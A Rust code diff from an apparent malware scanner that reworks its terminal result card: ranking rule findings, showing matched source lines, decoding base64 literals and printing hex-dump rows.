@@ -1,26 +1,29 @@
-//! The terminal result card, the `--format tiny` writer, and the
-//! human-facing account of fetched dependencies.
+//! What the terminal result card says: the artifact's strongest rules beneath
+//! the source lines they matched, and the cards of what it fetched. Also the
+//! `--format tiny` writer.
 
 use std::borrow::Cow;
-use std::collections::{BTreeMap, HashMap, HashSet};
+use std::cell::OnceCell;
+use std::collections::{HashMap, HashSet};
 use std::fmt::Write as _;
 use std::io;
 use std::path::Path;
 
 use cleave::output::terminal_width;
+use cleave::types::ENCODING_DELIMITER;
 use cleave::{Criticality, FileAnalysis, Finding};
 use fletch::fetch::FetchRecord;
 
 use super::render_context::{Fetched, ReportIndex, fetched_subjects, registry_only};
-use super::verdict::{graver, trait_family, worst_first};
-use super::{
-    ARCHIVE_DELIMITER, EmbeddedFile, MemberEvals, Reason, ScanResult, archive_leaf, is_inside,
-};
+use super::verdict::{trait_family, worst_first};
+use super::{ARCHIVE_DELIMITER, MemberEvals, ScanResult, archive_leaf};
 use crate::fetch::DependencyRegistry;
 use crate::hopper::ReviewLabel;
-use crate::interpret::Interpretation;
+use crate::interpret::{Interpretation, LlmGrade};
 use crate::model::{Classification, Decision, Level};
-use crate::output::{self, BloomMark, DependencyStatus, Ink, TerminalTrait};
+use crate::output::card::{Card, Evidence, Line, Trait, Verdict};
+use crate::output::{self, BloomMark, Ink};
+use crate::remote::Settled;
 
 /// Write the `--format tiny` view (machine/LLM-facing, never colored): one
 /// ML-verdict line — the gate, the model probability, matched false-positive
@@ -128,15 +131,17 @@ pub(super) struct CardHead<'a> {
     pub(super) decision: &'a Decision,
     /// The artifact's own reading, before any member or dependency raised it.
     pub(super) own: Classification,
-    /// What raised `decision` above `own`, for the banner; see [`raised_by`].
-    pub(super) raised_by: Option<String>,
-    /// What a review ruled these bytes to be, when Uplink said one did: the
-    /// stamp carries its mark in place of a confidence.
+    /// What a review ruled these bytes to be, when Uplink said one did.
     pub(super) review: Option<ReviewLabel>,
-    pub(super) reasons: &'a [Reason],
+    /// What Uplink's word did to the verdict: its mark stands in place of a
+    /// confidence.
+    pub(super) settled: Option<Settled>,
     pub(super) interpretation: Option<&'a Interpretation>,
     /// Uplink's reason, when no LLM interpretation was asked for.
     pub(super) uplink_reason: Option<&'a str>,
+    /// The outside evidence Uplink raised the verdict on, which no rule here
+    /// produces: what the artifact points at, and who cites it.
+    pub(super) citations: &'a [crate::hopper::Finding],
     pub(super) sha256: &'a str,
     pub(super) label: &'a str,
     pub(super) bloom_mark: Option<BloomMark>,
@@ -144,14 +149,41 @@ pub(super) struct CardHead<'a> {
 }
 
 impl CardHead<'_> {
-    /// Whether a review cleared the artifact and the rules left it there.
+    /// Whether Uplink's word leaves the artifact benign: a review or the
+    /// filters cleared it, or its juror lowered it there.
     pub(super) fn cleared(&self) -> bool {
-        self.review == Some(ReviewLabel::Good) && self.decision.class == Classification::Benign
+        self.settled.is_some() && self.decision.class == Classification::Benign
+    }
+
+    /// Whether Uplink lowered the analysis here to benign: the card is then
+    /// its heading, over a hostile rule if one fired.
+    fn overruled(&self) -> bool {
+        self.settled == Some(Settled::Lowered) && self.cleared()
+    }
+
+    /// The sentence that explains the verdict, when one does. An
+    /// interpretation that graded the artifact below its verdict, or
+    /// Uplink's account of an artifact whose verdict rests on what it points
+    /// at, describes something other than why the card reads as it does, and
+    /// the evidence leads instead.
+    fn said(&self) -> Option<&str> {
+        match self.interpretation {
+            Some(Interpretation::Graded(graded)) => {
+                let read = match graded.grade {
+                    LlmGrade::Benign => Classification::Benign,
+                    LlmGrade::Suspicious => Classification::Suspicious,
+                    LlmGrade::Hostile => Classification::Hostile,
+                };
+                (read >= self.decision.class).then_some(graded.interpretation.as_str())
+            }
+            Some(Interpretation::Failed(_)) => None,
+            None => self.uplink_reason.filter(|_| self.citations.is_empty()),
+        }
     }
 }
 
-/// What the card claims this artifact *is*, in the row under its name: an
-/// identity cleave read out of the bytes themselves.
+/// What the card claims this artifact *is*, beside its name: an identity
+/// cleave read out of the bytes themselves.
 fn terminal_identity_summary(root: &FileAnalysis, label: &str) -> Option<String> {
     let identity = root.identity.as_ref()?;
     let (what, title) = if let Some(claim) = &identity.title {
@@ -184,8 +216,8 @@ fn terminal_identity_summary(root: &FileAnalysis, label: &str) -> Option<String>
     // A package name/version already spelled by its filename contributes
     // nothing. Compare semantic tokens so archive punctuation and suffixes do
     // not defeat the check (`nordpass 1.0.2` == `nordpass-1.0.2.tgz`). A
-    // document title or identity carrying producer information still earns the
-    // line because it adds a useful claim about the artifact.
+    // document title or identity carrying producer information still earns
+    // its place because it adds a useful claim about the artifact.
     if !title && detail.is_none() && terminal_label_contains_identity(label, &what) {
         return None;
     }
@@ -197,87 +229,22 @@ fn terminal_identity_summary(root: &FileAnalysis, label: &str) -> Option<String>
     })
 }
 
+/// A file's name as a location names it: the last component of its path
+/// inside the artifact.
 fn terminal_finding_path(path: &str) -> String {
-    if let Some(decoded) = decoded_region_display_path(path) {
-        return decoded;
-    }
     let path = collapse_decoded_dup(path);
-    let leaf = archive_leaf(&path);
+    let path = path
+        .split_once(ENCODING_DELIMITER)
+        .map_or(&*path, |(file, _)| file);
+    let leaf = archive_leaf(path);
     let name = leaf.rsplit('/').next().unwrap_or(leaf);
     terminal_safe_text(name)
 }
 
-fn terminal_note_line(file: &FileAnalysis, finding_id: &str) -> Option<u64> {
-    let notes = cleave::context::notes(&file.findings, &file.context);
-    let note = notes
-        .iter()
-        .flatten()
-        .find(|n| n.id.as_str() == finding_id)?;
-    context_line_at(file, note.off)
-}
-
 /// The source line holding byte `offset` of `file`, when one of its context
-/// windows covers that byte and knows its line. Byte offsets are precise but
-/// add little triage value in the compact trait grid; without a line, the
-/// file name is the useful anchor.
+/// windows covers that byte and knows its line.
 fn context_line_at(file: &FileAnalysis, offset: u64) -> Option<u64> {
-    let window = file.context.iter().find(|w| {
-        offset
-            .checked_sub(w.loc)
-            .is_some_and(|rel| usize::try_from(rel).is_ok_and(|rel| rel < w.data.len()))
-    })?;
-    let base = window.line?;
-    let upto = usize::try_from(offset - window.loc).unwrap_or(usize::MAX);
-    let added = window.data[..upto].iter().filter(|&&b| b == b'\n').count();
-    Some(base.saturating_add(u64::try_from(added).unwrap_or(u64::MAX)))
-}
-
-/// Where a finding sits, for its card row: a line in the primary file, or a
-/// member path with its line when it is known.
-fn terminal_finding_location(
-    by_id: &HashMap<u32, &FileAnalysis>,
-    primary_id: Option<u32>,
-    file: &FileAnalysis,
-    finding: &Finding,
-) -> String {
-    // A composite reads from the member its sources point at; anything else
-    // from its own file's notes.
-    let (file, line) = file
-        .composite_sources
-        .get(finding.id.as_str())
-        .and_then(|sources| {
-            sources
-                .iter()
-                .find(|s| s.line.is_some() || s.offset.is_some())
-                .or_else(|| sources.first())
-        })
-        .and_then(|source| Some((*by_id.get(&source.file)?, source.line)))
-        .unwrap_or_else(|| (file, terminal_note_line(file, finding.id.as_str())));
-    if Some(file.id) == primary_id {
-        return line.map_or_else(String::new, |line| format!("line {line}"));
-    }
-    let mut location = terminal_finding_path(&file.path);
-    if let Some(line) = line {
-        let _ = write!(location, ":{line}");
-    }
-    location
-}
-
-/// Whether a finding points at a place in the bytes — a matched span, or a
-/// composite leg at a line or offset — rather than describing the file as a
-/// whole: a member count, an entropy figure, a name. A notable whole-file
-/// property is a fact about the artifact, not evidence of what it does, so
-/// the card leaves it to the JSON; the same rule keeps the LLM view to
-/// annotations beside code.
-fn finding_is_anchored(file: &FileAnalysis, finding: &Finding) -> bool {
-    file.composite_sources
-        .get(finding.id.as_str())
-        .is_some_and(|sources| {
-            sources
-                .iter()
-                .any(|s| s.line.is_some() || s.offset.is_some())
-        })
-        || !cleave::types::finding_spans(finding).is_empty()
+    source_line(file, Anchor::Byte(offset))?.number
 }
 
 /// Whether a finding belongs to the file that lists it.
@@ -293,27 +260,28 @@ fn finding_is_native(file: &FileAnalysis, finding: &Finding) -> bool {
     finding.src.is_none() || file.composite_sources.contains_key(finding.id.as_str())
 }
 
-/// The (at most three) findings a card shows for `files`, the first of which is
-/// the card's primary file: strongest severity first, shallower layers before
-/// deeper ones, one per behavioral family before a second from any. Nothing
-/// weaker than `floor` is listed (see [`row_floor`]), and a notable finding
-/// must be anchored ([`finding_is_anchored`]). One hostile finding ends the
-/// list: it is sufficient for triage, and further rows only repeat support for
-/// a verdict the first already makes unambiguously.
-fn terminal_top_traits(files: &[&FileAnalysis], floor: Criticality) -> Vec<TerminalTrait> {
-    top_traits(files, floor, 1)
-}
+/// Most rules a card shows: enough to see what the artifact does, few
+/// enough to read.
+const MAX_TRAITS: usize = 3;
 
-/// [`terminal_top_traits`], ending at `hostile_rows` hostile findings rather
-/// than one: a card whose verdict rests on several rules agreeing shows that
-/// many.
-fn top_traits(
-    files: &[&FileAnalysis],
+/// Most source lines shown beneath one rule.
+const MAX_LINES: usize = 3;
+
+/// Most files named for a verdict that no rule shown explains.
+const MAX_FLAGGED: usize = 3;
+
+/// Most dependencies a card nests; the rest are counted.
+const MAX_NESTED: usize = 5;
+
+/// Every finding of `files` at `floor` or above that is the file's own,
+/// strongest first: a finding native at several depths counts where it sits
+/// deepest, the member it really fired in. Among equals, shallower layers
+/// lead (a CHM-level dropper conclusion summarizes its embedded HTML
+/// primitive), then the more confident.
+fn ranked<'a>(
+    files: &[&'a FileAnalysis],
     floor: Criticality,
-    hostile_rows: usize,
-) -> Vec<TerminalTrait> {
-    let by_id: HashMap<u32, &FileAnalysis> = files.iter().map(|f| (f.id, *f)).collect();
-    let primary_id = files.first().map(|f| f.id);
+) -> Vec<(&'a FileAnalysis, &'a Finding)> {
     let mut deepest: HashMap<&str, u32> = HashMap::new();
     for file in files {
         for finding in file.findings.iter().filter(|f| finding_is_native(file, f)) {
@@ -323,7 +291,6 @@ fn top_traits(
                 .or_insert(file.depth);
         }
     }
-
     let mut ranked: Vec<(&FileAnalysis, &Finding)> = files
         .iter()
         .flat_map(|&file| {
@@ -331,19 +298,11 @@ fn top_traits(
             file.findings.iter().filter_map(move |finding| {
                 (finding_is_native(file, finding)
                     && finding.crit >= floor
-                    && deepest
-                        .get(finding.id.as_str())
-                        .is_none_or(|depth| *depth == file.depth)
-                    && (finding.crit > Criticality::Notable || finding_is_anchored(file, finding)))
+                    && deepest.get(finding.id.as_str()) == Some(&file.depth))
                 .then_some((file, finding))
             })
         })
         .collect();
-    // Prefer conclusions made at the artifact's shallower layers: a CHM-level
-    // dropper conclusion summarizes its embedded HTML primitive, for example.
-    // Confidence resolves peers at the same layer. Within one severity, take one
-    // conclusion from each behavioral family before spending another row on a
-    // close sibling. A weaker tier never displaces an available stronger one.
     ranked.sort_by(|(file_a, a), (file_b, b)| {
         b.crit
             .rank()
@@ -351,51 +310,34 @@ fn top_traits(
             .then_with(|| file_a.depth.cmp(&file_b.depth))
             .then_with(|| b.conf.total_cmp(&a.conf))
     });
+    ranked
+}
 
-    let mut selected = Vec::with_capacity(3);
+/// The (at most [`MAX_TRAITS`]) findings a card shows, out of `ranked`:
+/// within one severity, one from each behavioral family before another from
+/// any, and never a weaker tier ahead of an available stronger one.
+fn strongest<'a>(
+    ranked: &[(&'a FileAnalysis, &'a Finding)],
+) -> Vec<(&'a FileAnalysis, &'a Finding)> {
+    let mut selected = Vec::with_capacity(MAX_TRAITS);
     let mut seen_ids = HashSet::new();
     let mut seen_families = HashSet::new();
-    for criticality in [
-        Criticality::Hostile,
-        Criticality::Suspicious,
-        Criticality::Notable,
-    ] {
+    for criticality in [Criticality::Hostile, Criticality::Suspicious] {
         for diversify in [true, false] {
-            for &(file, finding) in &ranked {
-                if finding.crit != criticality {
-                    continue;
-                }
+            for &(file, finding) in ranked {
                 let full_id = finding.id.as_str();
                 let base_id = crate::features::trait_path(full_id);
-                if seen_ids.contains(base_id) {
-                    continue;
-                }
                 let family = trait_family(full_id);
-                if diversify && seen_families.contains(family) {
-                    continue;
-                }
-                let description = if finding.desc.is_empty() {
-                    base_id
-                        .rsplit('/')
-                        .next()
-                        .unwrap_or(base_id)
-                        .replace('-', " ")
-                } else {
-                    terminal_safe_text(finding.desc.as_str())
-                };
-                if description.is_empty() {
+                if finding.crit != criticality
+                    || seen_ids.contains(base_id)
+                    || (diversify && seen_families.contains(family))
+                {
                     continue;
                 }
                 seen_ids.insert(base_id);
                 seen_families.insert(family);
-                selected.push(TerminalTrait {
-                    criticality: finding.crit,
-                    description,
-                    location: terminal_finding_location(&by_id, primary_id, file, finding),
-                });
-                let hostile_enough =
-                    criticality == Criticality::Hostile && selected.len() >= hostile_rows;
-                if hostile_enough || selected.len() == 3 {
+                selected.push((file, finding));
+                if selected.len() == MAX_TRAITS {
                     return selected;
                 }
             }
@@ -404,490 +346,514 @@ fn top_traits(
     selected
 }
 
-/// The card's head, top-down: verdict rule (or a plain badge when output is
-/// not colored) → artifact → claimed identity → registry → SHA-256.
-fn card_head(files: &[&FileAnalysis], head: &CardHead<'_>, is_container: bool) -> String {
-    let root = files.first().copied();
-    let file_type = root.map_or("", |f| f.file_type.as_str());
-    let size = root.map_or(0, |f| f.size);
-    let decision = head.decision;
-    // Each card *leads* with its blank separator (setting it off from the
-    // banner or the previous card) and ends flush — the footer brings its own
-    // spacing — so a clean scan's quiet summary still hugs the banner.
-    let mut out = output::card_top(&output::CardTop {
-        class: decision.class,
-        probability: decision.probability,
-        threshold: decision.threshold,
-        level: decision.level,
-        review: head.review,
-        note: head.raised_by.as_deref(),
-        label: head.label,
-        file_type,
-        size,
-        container: is_container,
-    });
-    let rows = [
-        root.and_then(|root| terminal_identity_summary(root, head.label))
-            .as_deref()
-            .and_then(output::terminal_identity_line),
-        head.provenance
-            .registry
-            .as_deref()
-            .and_then(output::terminal_registry_line),
-        output::terminal_hash_line(head.sha256, head.bloom_mark),
-    ];
-    for row in rows.into_iter().flatten() {
-        out.push_str(&row);
-        out.push('\n');
+/// A finding in a sentence: the rule's own, or its name in words.
+fn described(finding: &Finding) -> String {
+    if finding.desc.is_empty() {
+        let base_id = crate::features::trait_path(finding.id.as_str());
+        return base_id
+            .rsplit('/')
+            .next()
+            .unwrap_or(base_id)
+            .replace('-', " ");
     }
-    out
+    terminal_safe_text(finding.desc.as_str())
 }
 
-/// The terminal result card for the artifact whose own files are `files`
-/// (the first is its root): the head, the model's or the LLM's one-line
-/// reason, and the three strongest traits across the whole artifact. Plain
-/// (piped) output keeps the same information as unframed grep-able lines.
-pub(super) fn render_terminal_context(
-    files: &[&FileAnalysis],
-    head: &CardHead<'_>,
-    members: &MemberEvals,
-) -> String {
-    let is_container = files.iter().any(|f| f.depth > 0);
-
-    // A grab-bag archive (several independent packages zipped together) reads
-    // far better as a stack of per-package verdict cards than as one inherited
-    // verdict over a flat member list. When the archive holds two or more
-    // packages that independently scored suspicious+, switch to that layout.
-    // Not for an archive a review cleared: the ruling covers its members, so
-    // their own verdict cards would argue with the banner above them.
-    if is_container
-        && !head.cleared()
-        && let Some(cards) = render_archive_cards(files, head, members)
-    {
-        return cards;
-    }
-
-    let mut out = card_head(files, head, is_container);
-    if let Some(interp) = output::terminal_interpretation(head.interpretation)
-        .or_else(|| head.uplink_reason.map(output::terminal_uplink_reason))
-        // Without an LLM, keep the model's compact explanation in the same slot.
-        .or_else(|| output::terminal_trailer(head.reasons))
-    {
-        out.push_str(&interp);
-        out.push('\n');
-    }
-
-    // A cleared file held at suspicious is held there by the hostile rules
-    // that contest the review, so the card lists as many as it takes.
-    let contested = head.review == Some(ReviewLabel::Good) && !head.cleared();
-    let hostile_rows = if contested {
-        crate::remote::CONTESTING_HOSTILE_RULES
-    } else {
-        1
+/// The evidence a card shows for the artifact whose files are `files` (the
+/// first is its root): its strongest rules at `floor` or above, each beneath
+/// the lines it matched, grouped under the file that holds them; a line is
+/// shown once, under the first rule that matched it.
+fn evidence(files: &[&FileAnalysis], floor: Criticality) -> Vec<Evidence> {
+    let Some(root) = files.first().copied() else {
+        return Vec::new();
     };
-    let floor = row_floor(head.decision.class, head.review);
-    let traits = top_traits(files, floor, hostile_rows);
-    let body = output::terminal_trait_rows(&traits, terminal_width());
-    if !body.trim().is_empty() {
-        out.push_str(&body);
-    }
-    // Flush ending: the next card (or the footer) supplies the separator.
-    while out.ends_with("\n\n") {
-        out.pop();
-    }
-    out
-}
-
-/// The weakest finding a card for `verdict` lists. A suspicious or hostile
-/// verdict may fill its rows with notable findings, hints at what the model
-/// weighed; on a benign card they are unremarkable by definition, so only the
-/// static findings that disagree with the verdict show. A file a `review`
-/// cleared lists the same few even when the rules still contest it: what
-/// contests a person's ruling is a severe finding, never a hint.
-fn row_floor(verdict: Classification, review: Option<ReviewLabel>) -> Criticality {
-    if verdict >= Classification::Suspicious && review != Some(ReviewLabel::Good) {
-        Criticality::Notable
-    } else {
-        Criticality::Suspicious
-    }
-}
-
-/// What raised a card's verdict above the artifact's own reading, for its
-/// banner: `via <member>` when one of the artifact's own files did, `via N
-/// files` when several did, and the dependency (or `N dependencies`) when only
-/// fetched content reached the verdict. `None` when the artifact's own reading
-/// is the verdict, or when the LLM raised it — its line says why.
-pub(super) fn raised_by(
-    head: &CardHead<'_>,
-    members: &MemberEvals,
-    fetched: Fetched<'_>,
-    index: &ReportIndex<'_>,
-) -> Option<String> {
-    let verdict = head.decision.class;
-    if head.own >= verdict {
-        return None;
-    }
-    let sidecars: HashSet<u64> = fetched
-        .registries
-        .iter()
-        .map(|r| u64::from(r.file_id))
-        .collect();
-    let mut external = false;
-    let mut own = Vec::new();
-    for (&id, member) in members.iter().filter(|(_, m)| m.classification >= verdict) {
-        let fetched = u32::try_from(id).is_ok_and(|id| index.is_fetched(id));
-        if fetched || sidecars.contains(&id) {
-            external = true;
-        } else {
-            own.push(member);
+    let by_id: HashMap<u32, &FileAnalysis> = files.iter().map(|f| (f.id, *f)).collect();
+    let ranked = ranked(files, floor);
+    let mut shown: Vec<Evidence> = Vec::new();
+    for (file, finding) in strongest(&ranked) {
+        let (home, lines) = matched_lines(&by_id, files, file, finding);
+        let mut found = Trait {
+            lines,
+            description: described(finding),
+            criticality: finding.crit,
+        };
+        let path = evidence_path(root, &home.path);
+        match shown.iter_mut().find(|e| e.path == path) {
+            // A line an earlier rule already shows is not printed again:
+            // the rule hangs beneath what is there.
+            Some(evidence) => {
+                let seen: Vec<&Line> = evidence.traits.iter().flat_map(|t| &t.lines).collect();
+                found.lines.retain(|line| !seen.contains(&line));
+                evidence.traits.push(found);
+            }
+            None => shown.push(Evidence {
+                path,
+                traits: vec![found],
+            }),
         }
     }
-    match own.as_slice() {
-        [member] => return Some(format!("via {}", member_display_path(&member.path))),
-        [] => {}
-        many => return Some(format!("via {} files", many.len())),
+    shown
+}
+
+/// A file's path inside the artifact `root`, as a card heads its evidence:
+/// empty for the root itself, and a region decoded out of a file is shown
+/// under that file.
+fn evidence_path(root: &FileAnalysis, path: &str) -> String {
+    let path = collapse_decoded_dup(path);
+    let file = path
+        .split_once(ENCODING_DELIMITER)
+        .map_or(&*path, |(file, _)| file);
+    let inside = file
+        .strip_prefix(root.path.as_str())
+        .or_else(|| file.split_once(ARCHIVE_DELIMITER).map(|(_, inside)| inside))
+        .unwrap_or_default();
+    let inside = inside.strip_prefix(ARCHIVE_DELIMITER).unwrap_or(inside);
+    terminal_safe_text(&inside.replace(ARCHIVE_DELIMITER, "/"))
+}
+
+/// A place in a file: a byte, or a line.
+#[derive(Debug, Clone, Copy)]
+enum Anchor {
+    Byte(u64),
+    Line(u64),
+}
+
+/// Where `finding`, listed on `file`, matched: the file to show it under,
+/// and up to [`MAX_LINES`] of the lines it matched there. A composite reads
+/// from the member its legs point at; when that shows nothing, or for any
+/// other rule, from the finding's own spans, and failing those from where
+/// cleave placed its note. A rule that fired in a decoded region gives each
+/// decoded line it matched, the first beside the encoded line it came out of.
+fn matched_lines<'a>(
+    by_id: &HashMap<u32, &'a FileAnalysis>,
+    files: &[&'a FileAnalysis],
+    file: &'a FileAnalysis,
+    finding: &Finding,
+) -> (&'a FileAnalysis, Vec<Line>) {
+    let legs = file
+        .composite_sources
+        .get(finding.id.as_str())
+        .map_or(&[][..], Vec::as_slice);
+    let own = |offsets: Vec<u64>| -> Vec<(u32, Anchor)> {
+        offsets
+            .into_iter()
+            .map(|offset| (file.id, Anchor::Byte(offset)))
+            .collect()
+    };
+    let sources: [&dyn Fn() -> Vec<(u32, Anchor)>; 3] = [
+        &|| {
+            legs.iter()
+                .filter_map(|leg| {
+                    let at = leg
+                        .offset
+                        .map(Anchor::Byte)
+                        .or(leg.line.map(Anchor::Line))?;
+                    Some((leg.file, at))
+                })
+                .collect()
+        },
+        &|| {
+            own(cleave::types::finding_spans(finding)
+                .iter()
+                .map(|span| span[0])
+                .collect())
+        },
+        &|| {
+            own(cleave::context::notes(&file.findings, &file.context)
+                .iter()
+                .flatten()
+                .filter(|note| note.id.as_str() == finding.id.as_str())
+                .map(|note| note.off)
+                .collect())
+        },
+    ];
+    // A composite with nothing to show still belongs to the member it drew
+    // from, not to the container that lists it.
+    let fallback = legs
+        .first()
+        .and_then(|leg| by_id.get(&leg.file).copied())
+        .unwrap_or(file);
+    sources
+        .iter()
+        .map(|anchors| lines_at(by_id, files, &anchors()))
+        .find(|(_, lines)| !lines.is_empty())
+        .map_or((fallback, Vec::new()), |(home, lines)| {
+            (home.unwrap_or(fallback), lines)
+        })
+}
+
+/// The lines at `anchors`, read from the file the first of them is in: the
+/// first [`MAX_LINES`] places as cleave ordered them, then in reading order.
+fn lines_at<'a>(
+    by_id: &HashMap<u32, &'a FileAnalysis>,
+    files: &[&'a FileAnalysis],
+    anchors: &[(u32, Anchor)],
+) -> (Option<&'a FileAnalysis>, Vec<Line>) {
+    let Some(home) = anchors.first().and_then(|(id, _)| by_id.get(id).copied()) else {
+        return (None, Vec::new());
+    };
+    let mut lines: Vec<Line> = Vec::with_capacity(MAX_LINES);
+    for line in anchors
+        .iter()
+        .filter(|(id, _)| *id == home.id)
+        .filter_map(|(_, at)| source_line(home, *at))
+    {
+        let place = (line.number, line.offset);
+        if lines.len() < MAX_LINES && lines.iter().all(|seen| (seen.number, seen.offset) != place) {
+            lines.push(line);
+        }
     }
-    if !external {
+    lines.sort_by_key(|line| (line.number, line.offset));
+
+    let path = collapse_decoded_dup(&home.path);
+    let Some((parent, region)) = path.rsplit_once(ENCODING_DELIMITER) else {
+        // A rule that matched text still in its encoding is read beside
+        // what that text says.
+        for line in lines.iter_mut().filter(|line| line.number.is_some()) {
+            line.decoded = decoded_literal(&line.text);
+        }
+        return (Some(home), lines);
+    };
+    // `encoding@offset`: where in the parent the region was decoded from.
+    let mut encoded = region
+        .rsplit_once('@')
+        .and_then(|(_, offset)| offset.parse().ok())
+        .and_then(|offset| {
+            let parent = files.iter().find(|f| f.path == parent)?;
+            source_line(parent, Anchor::Byte(offset))
+        });
+    let lines = lines
+        .into_iter()
+        .map(|line| {
+            let encoded = encoded.take().unwrap_or_default();
+            Line {
+                number: encoded.number,
+                text: encoded.text,
+                decoded: Some(line.text),
+                focus: line.focus,
+                offset: None,
+            }
+        })
+        .collect();
+    (Some(home), lines)
+}
+
+/// What the base64 in `line` says, when it holds a long run of it that
+/// decodes to text: UTF-8, or the UTF-16 an encoded PowerShell command is
+/// written in. Whitespace is closed up as it is for a source line. `None`
+/// for a line that is not base64, or whose base64 is not text.
+fn decoded_literal(line: &str) -> Option<String> {
+    use base64::Engine as _;
+    /// Shorter runs are words and identifiers far more often than payloads.
+    const MIN_RUN: usize = 40;
+    let run = line
+        .split(|c: char| !(c.is_ascii_alphanumeric() || c == '+' || c == '/'))
+        .max_by_key(|run| run.len())
+        .filter(|run| run.len() >= MIN_RUN)?;
+    // The run as written; failing that its whole groups, which is what is
+    // left of one the row's reach cut short.
+    let decode = |text: &str| {
+        base64::engine::general_purpose::STANDARD_NO_PAD
+            .decode(text)
+            .ok()
+    };
+    let bytes = decode(run).or_else(|| decode(run.get(..run.len() - run.len() % 4)?))?;
+    // Mostly-zero high bytes: little-endian UTF-16 of mostly ASCII text.
+    let (pairs, rest) = bytes.as_chunks::<2>();
+    let wide =
+        rest.is_empty() && pairs.iter().filter(|[_, high]| *high == 0).count() * 2 > pairs.len();
+    let text = if wide {
+        char::decode_utf16(pairs.iter().map(|pair| u16::from_le_bytes(*pair)))
+            .collect::<Result<String, _>>()
+            .ok()?
+    } else {
+        String::from_utf8(bytes).ok()?
+    };
+    if text.chars().any(|c| c.is_control() && !c.is_whitespace()) {
         return None;
     }
-    let deps: Vec<String> = fetched_subjects(fetched, index)
-        .iter()
-        .filter(|s| s.verdict().is_some_and(|v| v.class >= verdict))
-        .map(|s| display_locator(&s.edge.locator))
-        .chain(
-            fetched
-                .registries
-                .iter()
-                .filter(|r| {
-                    members
-                        .get(&u64::from(r.file_id))
-                        .is_some_and(|m| m.classification >= verdict)
-                })
-                .map(|r| display_locator(&r.locator)),
-        )
-        .collect();
-    Some(match deps.as_slice() {
-        [one] => format!("via {one}"),
-        [] => "via dependencies".to_string(),
-        many => format!("via {} dependencies", many.len()),
+    let text = text.split_whitespace().collect::<Vec<_>>().join(" ");
+    (!text.is_empty()).then_some(text)
+}
+
+/// The place `at` in `file`, as a card shows it: a source line, or for a
+/// binary a row of bytes. `None` when no context window holds the place.
+fn source_line(file: &FileAnalysis, at: Anchor) -> Option<Line> {
+    let (window, at) = file.context.iter().find_map(|window| {
+        let data = &window.data;
+        let at = match at {
+            Anchor::Byte(offset) => usize::try_from(offset.checked_sub(window.loc)?).ok()?,
+            Anchor::Line(line) => {
+                let skip = usize::try_from(line.checked_sub(window.line?)?).ok()?;
+                match skip.checked_sub(1) {
+                    None => 0,
+                    Some(nth) => newlines(data).nth(nth)? + 1,
+                }
+            }
+        };
+        (at < data.len()).then_some((window, at))
+    })?;
+    excerpt_at(&window.data, at, window.line, window.loc)
+}
+
+/// What a card shows of `data` at byte `at`.
+///
+/// Text, when `first` numbers the line `data` starts on: the line holding
+/// `at`, its number, its text with runs of whitespace closed up and cut to
+/// what a row could ever show around the match. `None` for a blank line.
+///
+/// Bytes otherwise: sixteen of them from `at`, as a hex dump prints a row,
+/// at their offset in the file, where `data` starts at `base`.
+fn excerpt_at(data: &[u8], at: usize, first: Option<u64>, base: u64) -> Option<Line> {
+    /// Bytes of a line kept either side of the match: more than any row.
+    const REACH: usize = 480;
+    /// Bytes in a row of a hex dump.
+    const ROW: usize = 16;
+    let (before, after) = data.split_at_checked(at)?;
+    let Some(first) = first else {
+        let row = after.get(..after.len().min(ROW))?;
+        let mut hex = String::new();
+        for (index, byte) in row.iter().enumerate() {
+            if index > 0 && index % 4 == 0 {
+                hex.push(' ');
+            }
+            let _ = write!(hex, "{byte:02x}");
+        }
+        let seen: String = row
+            .iter()
+            .map(|&b| {
+                if b.is_ascii_graphic() || b == b' ' {
+                    char::from(b)
+                } else {
+                    '.'
+                }
+            })
+            .collect();
+        return (!row.is_empty()).then(|| Line {
+            offset: base.checked_add(at as u64),
+            // Four words of eight digits and the spaces between them.
+            text: format!("{hex:<35}  {seen}"),
+            ..Line::default()
+        });
+    };
+    let begin = newlines(before).last().map_or(0, |newline| newline + 1);
+    let above = newlines(before).count();
+    let number = first.checked_add(u64::try_from(above).ok()?)?;
+    let before = before.get(begin.max(at.saturating_sub(REACH))..)?;
+    let end = newlines(after).next().unwrap_or(after.len());
+    let after = after.get(..end.min(REACH))?;
+
+    // A cut the reach made is marked; the row cuts again to its own width.
+    let mut text = String::new();
+    if begin < at.saturating_sub(REACH) {
+        text.push('\u{2026}');
+    }
+    let mut focus = None;
+    let mut gap = false;
+    let before = String::from_utf8_lossy(before);
+    let after = String::from_utf8_lossy(after);
+    let matched = before.chars().count();
+    for (index, c) in before.chars().chain(after.chars()).enumerate() {
+        if c.is_whitespace() {
+            gap = true;
+            continue;
+        }
+        if gap && !text.is_empty() {
+            text.push(' ');
+        }
+        gap = false;
+        if focus.is_none() && index >= matched {
+            focus = Some(text.chars().count());
+        }
+        text.push(c);
+    }
+    if end > REACH {
+        text.push('\u{2026}');
+    }
+    (!text.is_empty()).then(|| Line {
+        number: Some(number),
+        focus: focus.unwrap_or_default(),
+        text,
+        ..Line::default()
     })
 }
 
-/// The id of the depth-1 ancestor of `file` — the top-level package it belongs
-/// to inside the root archive — or `None` for the root itself. `parent_id` is
-/// unreliable here (it is dropped for non-container members during compaction),
-/// so membership is decided by path: a file belongs to the depth-1 package whose
-/// path is the longest archive-prefix of its own.
-fn top_package_id(file: &FileAnalysis, roots: &[(u32, &str)]) -> Option<u32> {
-    if file.depth == 0 {
-        return None;
-    }
-    if file.depth == 1 {
-        return Some(file.id);
-    }
-    roots
-        .iter()
-        .filter(|(_, root)| is_inside(&file.path, root))
-        .max_by_key(|(_, root)| root.len())
-        .map(|(id, _)| *id)
+/// An artifact on this machine, read on first use: what lets a card show
+/// the place an answer names without analyzing the artifact. The digest the
+/// answer was asked by is the digest of these bytes, so its offsets are
+/// theirs.
+pub(crate) struct LocalBytes<'a> {
+    path: &'a Path,
+    whole: OnceCell<Option<Vec<u8>>>,
+    members: OnceCell<Option<cleave::ArchiveMembers>>,
 }
 
-/// One package inside a multi-package archive: its depth-1 root, the worst
-/// independent verdict among its files, and those files.
-struct Package {
-    id: u32,
-    decision: Decision,
-    members: Vec<u32>,
-}
+impl<'a> LocalBytes<'a> {
+    /// Largest artifact read for an excerpt; past it the place is named.
+    const MAX_READ: u64 = 256 << 20;
 
-/// The archive layout when every notable member is a single ordinary file:
-/// their strongest findings in one aligned grid under `out`'s banner, then a
-/// line for what was left out. `total` counts every package, notable or not.
-fn member_grid(
-    mut out: String,
-    notable: &[&Package],
-    total: usize,
-    by_id: &HashMap<u32, &FileAnalysis>,
-) -> Option<String> {
-    let mut traits = Vec::new();
